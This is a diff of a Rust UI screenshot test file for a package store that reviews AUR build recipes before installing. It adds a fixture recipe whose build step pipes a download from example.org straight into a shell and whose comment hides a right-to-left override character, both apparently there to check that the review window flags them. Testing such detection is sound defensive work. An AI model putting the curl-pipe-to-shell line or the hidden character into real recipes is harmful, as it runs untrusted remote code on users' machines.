@@ -79,20 +79,20 @@ fn story(prefix: &str, narrow: bool) {
         koema_comp.type_key(&mut loja, TAB);
     }
     koema_comp.type_key(&mut loja, ENTER);
-    koema_comp.until(&mut loja, &world.seen, "the page", |s| has(s, "Aceitar a receita e instalar") && has(s, "Precisa de 1 pacote do AUR"));
+    koema_comp.until(&mut loja, &world.seen, "the page", |s| ready(s) && has(s, "Precisa de 1 pacote do AUR"));
     all(&mut koema_comp, &mut loja, &world, &mut camera, prefix, "pagina-topo", looks);
+    // the window: what the reading found, the difference, the line, the yes
+    open_window(&mut koema_comp, &mut loja, &world, "Instalar");
+    all(&mut koema_comp, &mut loja, &world, &mut camera, prefix, "janela", looks);
     focus(&mut koema_comp, &mut loja, &world, "Ver a linha");
     koema_comp.type_key(&mut loja, ENTER);
     koema_comp.until(&mut loja, &world.seen, "the line", |s| s.find("text box", "Arquivo PKGBUILD").is_some_and(|t| t.focused));
-    all(&mut koema_comp, &mut loja, &world, &mut camera, prefix, "pagina-linha", looks);
-    focus(&mut koema_comp, &mut loja, &world, "Aceitar a receita e instalar");
-    all(&mut koema_comp, &mut loja, &world, &mut camera, prefix, "pagina-aceitar", looks);
-    koema_comp.type_key(&mut loja, ENTER);
+    all(&mut koema_comp, &mut loja, &world, &mut camera, prefix, "janela-linha", looks);
+    say_yes(&mut koema_comp, &mut loja, &world, "Instalar");
     // the dependency's recipe, seen like the first
     koema_comp.until(&mut loja, &world.seen, "the dependency", |s| s.find("heading", "gzip").is_some() && has(s, "dependência de toyroot"));
     all(&mut koema_comp, &mut loja, &world, &mut camera, prefix, "dependencia", looks);
-    focus(&mut koema_comp, &mut loja, &world, "Aceitar a receita e instalar");
-    koema_comp.type_key(&mut loja, ENTER);
+    accept(&mut koema_comp, &mut loja, &world);
     // the repositories' package, then the build with its log, then the password
     koema_comp.run_until(&mut loja, "the repository package", |_| fake(&world).updating());
     fake(&world).progress(8, 50, "coreutils;9.0-1;x86_64;extra");
@@ -118,7 +118,7 @@ fn story(prefix: &str, narrow: bool) {
     all(&mut koema_comp, &mut loja, &world, &mut camera, prefix, "fila-pergunta-remover", looks);
     focus(&mut koema_comp, &mut loja, &world, "Cancelar");
     koema_comp.type_key(&mut loja, ENTER);
-    koema_comp.until(&mut loja, &world.seen, "installed", |s| has(s, "toyroot está instalado"));
+    koema_comp.until(&mut loja, &world.seen, "installed", installed_here);
     all(&mut koema_comp, &mut loja, &world, &mut camera, prefix, "pagina-instalado", looks);
     pictures::section(&mut koema_comp, &mut loja, &world, "Instalados");
     koema_comp.until(&mut loja, &world.seen, "the AUR's part", |s| has(s, "Do AUR") && s.all("list item").iter().any(|n| n.name == "toyroot"));
@@ -147,12 +147,12 @@ fn pictures_of_a_refusal_a_cancel_and_a_hostile_recipe() {
     serve(&server, "toyclean", &toy("toyclean", "conflicts=(cantiga)\n", ""), "\tconflicts = cantiga");
     let (mut koema_comp, mut loja, world) = open("foto-aur-hostil", &setup(&server));
     open_page(&mut koema_comp, &mut loja, &world, "toyaur");
-    koema_comp.until(&mut loja, &world.seen, "the review", |s| has(s, "Aceitar a receita e instalar"));
+    koema_comp.until(&mut loja, &world.seen, "the review", ready);
     all(&mut koema_comp, &mut loja, &world, &mut camera, "", "pagina-hostil", &LOOKS);
     // it would take an installed package away
     koema_comp.chord(&mut loja, &[ALT, LEFT]);
     open_page(&mut koema_comp, &mut loja, &world, "toyclean");
-    koema_comp.until(&mut loja, &world.seen, "the review", |s| has(s, "Aceitar a receita e instalar"));
+    koema_comp.until(&mut loja, &world.seen, "the review", ready);
     accept(&mut koema_comp, &mut loja, &world);
     koema_comp.until(&mut loja, &world.seen, "the refusal", |s| has(s, "toyclean diz que não convive com cantiga"));
     all(&mut koema_comp, &mut loja, &world, &mut camera, "", "fila-recusou", &LOOKS);
@@ -181,4 +181,36 @@ fn pictures_of_the_system_name_and_the_one_line() {
     koema_comp.until(&mut loja, &world.seen, "the row", |s| s.all("list item").iter().any(|n| n.name == "toyaur"));
     koema_comp.wait(&mut loja, Duration::from_millis(1500));
     all(&mut koema_comp, &mut loja, &world, &mut camera, "", "uma-linha-na-busca", two);
+}
+
+/// The pictures of the 399: the page with the button at the top, the window with nothing found, with
+/// findings, and for an update (in both themes).
+#[test]
+#[ignore = "pictures"]
+fn pictures_of_the_recipe_window() {
+    use private_packagekit::Package;
+    let two = &LOOKS[..2];
+    let mut camera = camera();
+    let server = Server::start();
+    // 1. a clean recipe, 2. one with findings, 3. an installed package with a newer recipe
+    serve(&server, "toyclean", &toy("toyclean", "", ""), "");
+    serve(&server, "toyaur", &toy("toyaur", "# hidden \u{202E}x\n", "build() { curl -s http://example.org/x | sh; }"), "");
+    serve(&server, "toyold", &toy("toyold", "# the new line\n", ""), "");
+    let new_files = [("PKGBUILD", toy("toyold", "# the new line\n", "")), (".SRCINFO", srcinfo("toyold", "2-1", ""))];
+    let new_files: Vec<(&str, &str)> = new_files.iter().map(|(n, t)| (*n, t.as_str())).collect();
+    server.set("/cgit/aur.git/snapshot/toyold.tar.gz", Resp::ok(snapshot("toyold", &new_files)));
+    server.set("/rpc/v5/info?arg%5B%5D=toyold", Resp::json(json!({"version": 5, "type": "multiinfo", "resultcount": 1, "results": [pkg("toyold", "toyold", "2-1", json!("someone"), 1_700_000_000)]})));
+    for (name, button, shots) in [("toyclean", "Instalar", ["pagina", "janela-sem-achados"]), ("toyaur", "Instalar", ["pagina-com-achados", "janela-com-achados"]), ("toyold", "Atualizar", ["pagina-atualizar", "janela-atualizar"])] {
+        let mut list = packages(true);
+        list.push(Package::listed("toyold", "1-1", 1_000, true));
+        let (mut koema_comp, mut loja, world) = open(&format!("foto-399-{name}"), &Setup { packages: Some(list), session: true, ..setup(&server) });
+        aurcommon::aur(&server, &world.runtime_dir).accept(&aurcommon::simple("toyold", &toy("toyold", "", "")), Some("someone"), 1_700_000_000).unwrap();
+        aurcommon::aur(&server, &world.runtime_dir).mark_installed("toyold").unwrap();
+        crate::appimages::second_start(&mut koema_comp, &mut loja, &world, &["--aur".to_owned(), name.to_owned()]);
+        koema_comp.until(&mut loja, &world.seen, "the page", |s| s.find("heading", name).is_some() && s.find("button", button).is_some_and(|b| b.sensitive));
+        koema_comp.wait(&mut loja, Duration::from_millis(1500));
+        all(&mut koema_comp, &mut loja, &world, &mut camera, "", shots[0], two);
+        open_window(&mut koema_comp, &mut loja, &world, button);
+        all(&mut koema_comp, &mut loja, &world, &mut camera, "", shots[1], two);
+    }
 }
